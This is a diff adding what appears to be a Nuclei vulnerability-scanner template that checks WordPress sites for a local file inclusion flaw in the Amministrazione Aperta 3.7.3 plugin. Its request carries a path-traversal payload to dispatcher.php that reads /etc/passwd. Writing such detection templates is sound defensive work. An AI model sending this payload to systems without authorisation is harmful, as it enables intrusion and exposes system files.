@@ -1,0 +1,28 @@
+id: amministrazione-aperta-lfi
+info:
+  name: WordPress Amministrazione Aperta 3.7.3 - Local File Inclusion
+  severity: high
+  tags:
+  - wp-plugin
+  - lfi
+  - wp
+  - edb
+  - wordpress
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/amministrazione-aperta/wpgov/dispatcher.php?open=../../../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
